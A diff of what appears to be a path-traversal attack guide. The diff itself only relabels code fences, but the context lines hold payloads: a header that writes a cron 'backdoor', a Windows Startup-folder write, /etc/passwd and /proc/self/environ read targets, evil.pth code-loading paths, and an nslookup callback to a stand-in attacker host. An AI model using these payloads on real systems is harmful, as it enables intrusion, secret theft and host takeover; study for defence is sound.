@@ -62,7 +62,7 @@ Device image upload API constructs path from three attacker-controllable inputs:
 
 RFC 2231 parameter quoting lets extension embed full path:
 
-```
+```text
 Content-Type: image/png;a="/../../../../../etc/cron.d/backdoor"
 ```
 
@@ -147,7 +147,7 @@ Content-Type: image/lnk
 <LNK binary blob — generated with pylnk pointing to attacker payload>
 ```
 
-```
+```text
 "uniqueId": "../../../../../../ProgramData/Microsoft/Windows/Start Menu/Programs/StartUp/device"
 ```
 
@@ -169,7 +169,7 @@ Content-Type: image/lnk
 `/api/pull` downloads model layers from user registry. Manifest's `digest`
 constructs path:
 
-```
+```text
 /root/.ollama/models/blobs/<digest>
 ```
 
@@ -274,7 +274,7 @@ GET /media/..%2F..%2Fetc%2Fpasswd HTTP/1.1
 
 **High-value targets:**
 
-```
+```text
 ../../etc/passwd
 ../../proc/self/environ          # VIRTUAL_ENV, PYTHONPATH, secrets
 ../../proc/self/cmdline
@@ -318,7 +318,7 @@ curl -X POST "https://target.example.com/api/upload" \
 
 **Practical site-packages targets:**
 
-```
+```text
 /usr/local/lib/python3.X/dist-packages/evil.pth
 /opt/<app>/.venv/lib/python3.X/site-packages/evil.pth
 /home/<app>/.local/lib/python3.X/site-packages/evil.pth
@@ -346,7 +346,7 @@ OOB confirmation:
 import os; os.system("nslookup rce-confirmed.attacker-oob.example.com")
 ```
 
-```
+```text
 Attacker-controlled input → Path traversal → Arbitrary file write → OS/runtime auto-load path → Code execution as service user (root in default configs) → Full host compromise
 ```
 
